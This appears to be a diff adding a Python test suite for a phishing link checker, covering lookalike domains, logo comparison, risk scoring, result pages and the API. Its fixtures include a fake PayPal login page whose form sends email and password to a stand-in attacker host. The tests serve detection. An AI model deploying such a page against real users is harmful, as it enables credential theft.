@@ -1,0 +1,295 @@
+"""The one-step link check: brand and logo comparison, warning signs, score bands, page and API."""
+
+import io
+import os
+import unittest
+from datetime import datetime, timedelta, timezone
+from unittest.mock import patch
+from urllib.parse import urlsplit
+
+from PIL import Image, ImageDraw
+
+from helpers import post, prepare_client, sign_in
+
+import app
+import brands
+import history
+import link_check
+import live_analysis
+import whois_lookup
+
+API_KEY = "test-key-0123456789abcdef"
+
+
+def _icon(colour, shape):
+    image = Image.new("RGBA", (32, 32), (255, 255, 255, 0))
+    draw = ImageDraw.Draw(image)
+    if shape == "circle":
+        draw.ellipse((4, 4, 28, 28), fill=colour)
+    else:
+        draw.rectangle((2, 10, 30, 22), fill=colour)
+        draw.polygon([(16, 2), (30, 30), (2, 30)], fill=(0, 0, 0, 255))
+    buffer = io.BytesIO()
+    image.save(buffer, "PNG")
+    return buffer.getvalue()
+
+
+PAYPAL_ICON = _icon((0, 48, 135, 255), "mark")
+OTHER_ICON = _icon((220, 120, 0, 255), "circle")
+
+PHISH = b"""<html><head><title>Log in to your PayPal account</title><link rel="icon" href="/favicon.png"></head>
+<body><img src="/img/paypal-logo.png" alt="PayPal"><h1>Your account has been limited</h1>
+<p>Verify your account within 24 hours or your account will be suspended.</p>
+<form action="https://collect.evil-host.ru/p.php" method="post"><input name="email"><input type="password" name="pw">
+<button>Log In</button></form><p>Copyright 2024 PayPal Inc.</p></body></html>"""
+OFFICIAL = (b"""<html><head><title>PayPal: Pay, Send and Save Money</title><meta property="og:site_name" content="PayPal">
+<link rel="icon" href="/favicon.ico"></head><body><img src="/logo.png" alt="PayPal logo"><h1>Pay, send and save</h1><p>"""
+            + b"PayPal lets you pay online securely. " * 20
+            + b"""</p><form action="/signin"><input name="email"><input type="password"></form>
+<p>(c) 1999-2026 PayPal. All rights reserved.</p></body></html>""")
+NEWS = (b"""<html><head><title>PayPal shares rise after earnings | Daily Markets</title>
+<meta property="og:site_name" content="Daily Markets"></head><body><h1>PayPal shares rise</h1><p>"""
+        + b"PayPal reported revenue. Analysts expect PayPal to grow. " * 5 + b"</p></body></html>")
+RECIPE = (b"""<html><head><title>Apple pie recipe | Grandma's Kitchen</title><meta property="og:site_name" content="Grandma's Kitchen">
+</head><body><h1>Classic apple pie</h1><p>""" + b"Slice the apples and bake for 45 minutes. " * 20 + b"</p></body></html>")
+HOTLINK = b"""<html><head><title>Account verification</title>
+<link rel="icon" href="https://www.paypalobjects.com/webstatic/icon/pp258.png"></head><body>
+<img class="site-logo" src="https://www.paypalobjects.com/webstatic/mktg/logo/pp_cc_mark_111x69.jpg">
+<form><input type="password"></form><p>Sign in to your PayPal account to continue.</p></body></html>"""
+CARD_FORM = (b"""<html><head><title>Rewards</title></head><body><h1>Claim your reward</h1>
+<form action="/pay"><input name="cardnumber" placeholder="Card number"><input name="cvv"></form></body></html>""")
+
+SITES = {
+    "paypal-secure-login.xyz": (PHISH, {"/favicon.png": PAYPAL_ICON}),
+    "secure-account-check.web.app": (PHISH, {"/favicon.png": OTHER_ICON}),
+    "www.paypal.com": (OFFICIAL, {"/favicon.ico": PAYPAL_ICON}),
+    "dailymarkets.com": (NEWS, {"/favicon.ico": OTHER_ICON}),
+    "grandmas-kitchen.com": (RECIPE, {}),
+    "rewards-centre.example": (CARD_FORM, {}),
+    "account-verify-center.com": (HOTLINK, {}),
+}
+
+
+def fake_fetch(url, max_bytes, deadline=None, same_origin_only=False):
+    parts = urlsplit(url)
+    if parts.hostname not in SITES:
+        raise live_analysis.LiveAnalysisError("The website hostname could not be resolved.", 502)
+    html, files = SITES[parts.hostname]
+    path = parts.path or "/"
+    if path in files:
+        return live_analysis._FetchedResource(url, 200, "image/png", files[path], ["93.184.216.34"], tls_verified=True)
+    if path.endswith((".png", ".ico", ".svg")):
+        return live_analysis._FetchedResource(url, 404, "text/html", b"", ["93.184.216.34"], tls_verified=True)
+    return live_analysis._FetchedResource(url, 200, "text/html; charset=utf-8", html, ["93.184.216.34"], tls_verified=True)
+
+
+def check(url, whois=None):
+    link_check._icon_cache.clear()
+    with patch("live_analysis._fetch_resource", side_effect=fake_fetch), \
+            patch("whois_lookup.lookup", side_effect=lambda domain: whois):
+        return link_check.check_link(url)
+
+
+def keys(result):
+    return {item["key"] for item in result["signals"]}
+
+
+class BrandCatalogueTests(unittest.TestCase):
+    def test_lookalike_domains(self):
+        for domain, brand in (("paypa1.com", "paypal"), ("arnazon.in", "amazon"), ("gooogle.com", "google"),
+                              ("app1e.com", "apple"), ("hdfcbamk.com", "hdfc"), ("flipkarts.shop", "flipkart")):
+            with self.subTest(domain=domain):
+                self.assertEqual(brands.lookalike_of(domain)[0].key, brand)
+        for domain in ("paypal.com", "finance.com", "apply.com", "example.com", "amazon.in", "github.com"):
+            with self.subTest(domain=domain):
+                self.assertIsNone(brands.lookalike_of(domain))
+
+    def test_brand_names_in_text_need_whole_words_for_short_names(self):
+        self.assertEqual([b.key for b in brands.brands_in_text("Log in to your PayPal account")], ["paypal"])
+        self.assertEqual(brands.brands_in_text("subito and upside"), [])
+        self.assertEqual([b.key for b in brands.brands_in_text("Bank of America | Online Banking")], ["bankofamerica"])
+
+    def test_logo_comparison(self):
+        self.assertTrue(link_check.compare_logos(PAYPAL_ICON, PAYPAL_ICON)["match"])
+        different = link_check.compare_logos(PAYPAL_ICON, OTHER_ICON)
+        self.assertFalse(different["match"])
+        self.assertLess(different["similarity"], 80)
+        self.assertIsNone(link_check.compare_logos(b"not an image", PAYPAL_ICON))
+
+
+class LinkCheckTests(unittest.TestCase):
+    def setUp(self):
+        self.official_icon = patch("link_check._official_icon_bytes", return_value=PAYPAL_ICON)
+        self.official_icon.start()
+
+    def tearDown(self):
+        self.official_icon.stop()
+
+    def test_impersonating_page_with_copied_logo_is_phishing(self):
+        result = check("https://paypal-secure-login.xyz/signin")
+        self.assertEqual(result["level"], "high")
+        self.assertEqual(result["label"], "Phishing")
+        self.assertGreaterEqual(result["score"], 85)
+        self.assertEqual(result["brand"]["key"], "paypal")
+        self.assertFalse(result["brand"]["official"])
+        self.assertTrue(result["logo_compare"]["match"])
+        self.assertIn("PayPal", result["headline"])
+        self.assertTrue({"impersonation", "logo_copied", "password_offsite", "brand_in_address"} <= keys(result))
+        self.assertTrue(result["site"]["logo"].startswith("data:image/png;base64,"))
+
+    def test_impersonation_on_free_hosting_without_copied_logo(self):
+        result = check("https://secure-account-check.web.app/")
+        self.assertEqual(result["level"], "high")
+        self.assertIn("free_hosting", keys(result))
+        self.assertFalse(result["logo_compare"]["match"])
+
+    def test_official_site_looks_safe(self):
+        result = check("https://www.paypal.com/signin")
+        self.assertEqual(result["level"], "low")
+        self.assertLessEqual(result["score"], 10)
+        self.assertTrue(result["brand"]["official"])
+        self.assertIsNone(result["logo_compare"])
+        self.assertIn("official website", result["headline"])
+
+    def test_articles_and_recipes_do_not_claim_a_brand(self):
+        for url in ("https://dailymarkets.com/paypal", "https://grandmas-kitchen.com/apple-pie"):
+            with self.subTest(url=url):
+                result = check(url)
+                self.assertEqual(result["level"], "low")
+                self.assertIsNone(result["brand"])
+                self.assertNotIn("impersonation", keys(result))
+
+    def test_logo_hotlinked_from_brand_servers_counts_as_a_claim(self):
+        result = check("https://account-verify-center.com/")
+        self.assertIn("impersonation", keys(result))
+        self.assertEqual(result["level"], "high")
+        self.assertIn("logo loaded from PayPal's servers", result["brand"]["evidence"])
+
+    def test_card_form_on_unknown_site_is_flagged(self):
+        self.assertIn("sensitive_form", keys(check("https://rewards-centre.example/")))
+
+    def test_unreachable_lookalike_is_judged_from_the_address(self):
+        result = check("https://paypa1-login.top/verify")
+        self.assertFalse(result["fetched"])
+        self.assertEqual(result["level"], "high")
+        self.assertIn("lookalike", keys(result))
+        self.assertIn("based on the link alone", result["advice"])
+
+    def test_brand_in_address_with_scam_words(self):
+        result = check("https://sbi-kyc-update.in/")
+        self.assertEqual(result["level"], "high")
+        self.assertTrue({"brand_in_address", "host_words"} <= keys(result))
+
+    def test_address_only_warning_signs(self):
+        self.assertIn("random_domain", keys(check("http://4169e1.com/q")))
+        self.assertIn("email_in_link", keys(check("http://www.budgetbots.com/x/index.php?email=USER@DOMAIN.com")))
+        self.assertIn("cms_folder", keys(check("http://vitahaus.com.br/wp-admin/css/blue/Dropbox/main.html")))
+        self.assertIn("brand_in_path", keys(check("http://vitahaus.com.br/wp-admin/css/blue/Dropbox/main.html")))
+        self.assertEqual(check("http://192.168.0.1/login")["level"], "elevated")
+
+    def test_new_domain_raises_and_old_domain_lowers_the_score(self):
+        now = datetime.now(timezone.utc)
+        young = check("https://rewards-centre.example/", whois_lookup.WhoisResult(True, now - timedelta(days=5)))
+        self.assertIn("new_domain", keys(young))
+        old = check("https://dailymarkets.com/paypal", whois_lookup.WhoisResult(True, now - timedelta(days=3650)))
+        self.assertEqual(old["site"]["domain_age_days"], 3650)
+        self.assertTrue(any("10 years" in text for text in old["good_signs"]))
+
+    def test_bad_input(self):
+        for value in ("", "two words", "ftp://example.com/file"):
+            with self.subTest(value=value):
+                with self.assertRaises(link_check.LinkCheckError):
+                    link_check.check_link(value)
+
+    def test_summary_shape_for_history(self):
+        summary = link_check.to_summary(check("https://paypal-secure-login.xyz/signin"))
+        self.assertEqual(summary["overall_level"], "high")
+        self.assertEqual(summary["overall_label"], "Phishing")
+        self.assertIn("score", summary)
+        self.assertEqual(summary["modules"][1]["title"], "Brand and logo comparison")
+
+
+class LinkCheckPageTests(unittest.TestCase):
+    def setUp(self):
+        history.clear()
+        self.client = prepare_client(app.app)
+        sign_in(self.client)
+        self.official_icon = patch("link_check._official_icon_bytes", return_value=PAYPAL_ICON)
+        self.official_icon.start()
+
+    def tearDown(self):
+        self.official_icon.stop()
+
+    def post_check(self, url):
+        link_check._icon_cache.clear()
+        with patch("live_analysis._fetch_resource", side_effect=fake_fetch):
+            return post(self.client, "/check", {"url": url})
+
+    def test_home_is_the_link_box(self):
+        page = self.client.get("/")
+        self.assertEqual(page.status_code, 200)
+        self.assertIn(b"Is this link safe?", page.data)
+        self.assertIn(b'action="/check#result"', page.data)
+        self.assertIn(b"Check a message", page.data)
+
+    def test_phishing_result_page(self):
+        response = self.post_check("https://paypal-secure-login.xyz/signin")
+        self.assertEqual(response.status_code, 200)
+        body = response.data
+        for text in (b"score-card--high", b"Phishing", b"Website vs. the real brand", b"paypal.com",
+                     b"Logo copied from PayPal", b"Why we flagged it", b"Saved to history"):
+            self.assertIn(text, body)
+        scan = history.search(kind="link")[0][0]
+        self.assertEqual(scan["level"], "high")
+        detail = self.client.get("/history/" + scan["id"])
+        self.assertEqual(detail.status_code, 200)
+        self.assertIn(b"Website vs. the real brand", detail.data)
+        self.assertIn(b"Logo images are not kept in history", detail.data)
+        report = self.client.get("/history/" + scan["id"] + "/report")
+        self.assertIn(b"risk score", report.data)
+
+    def test_safe_result_page(self):
+        response = self.post_check("https://www.paypal.com/signin")
+        self.assertIn(b"score-card--low", response.data)
+        self.assertIn(b"Same website. This is the real PayPal.", response.data)
+
+    def test_invalid_input_shows_error(self):
+        response = post(self.client, "/check", {"url": "not a link at all"})
+        self.assertEqual(response.status_code, 400)
+        self.assertIn(b'aria-invalid="true"', response.data)
+
+    def test_get_redirects_home(self):
+        self.assertEqual(self.client.get("/check").status_code, 302)
+
+    def test_message_page_offers_to_check_its_links(self):
+        response = post(self.client, "/text-analysis", {"message": "Your parcel is on hold. Pay at www.indiapost-track.top/pay"})
+        self.assertIn(b"Links in this message", response.data)
+        self.assertIn(b'value="www.indiapost-track.top/pay"', response.data)
+        self.assertIn(b"Check this link", response.data)
+
+
+class LinkCheckAPITests(unittest.TestCase):
+    def setUp(self):
+        history.clear()
+        self.client = app.app.test_client()
+        app.app.config["RATE_LIMIT_ENABLED"] = False
+
+    def test_check_endpoint(self):
+        link_check._icon_cache.clear()
+        with patch.dict(os.environ, {"PHISHING_API_KEYS": "tester:" + API_KEY}), \
+                patch("live_analysis._fetch_resource", side_effect=fake_fetch), \
+                patch("link_check._official_icon_bytes", return_value=PAYPAL_ICON):
+            response = self.client.post("/api/v1/check", json={"url": "https://paypal-secure-login.xyz/signin"},
+                                        headers={"X-API-Key": API_KEY})
+            missing = self.client.post("/api/v1/check", json={}, headers={"X-API-Key": API_KEY})
+        self.assertEqual(response.status_code, 200)
+        body = response.get_json()
+        self.assertEqual(body["verdict"], "Phishing")
+        self.assertGreaterEqual(body["score"], 85)
+        self.assertTrue(body["reasons"])
+        self.assertNotIn("data:image", str(body))
+        self.assertEqual(missing.status_code, 400)
+
+
+if __name__ == "__main__":
+    unittest.main()
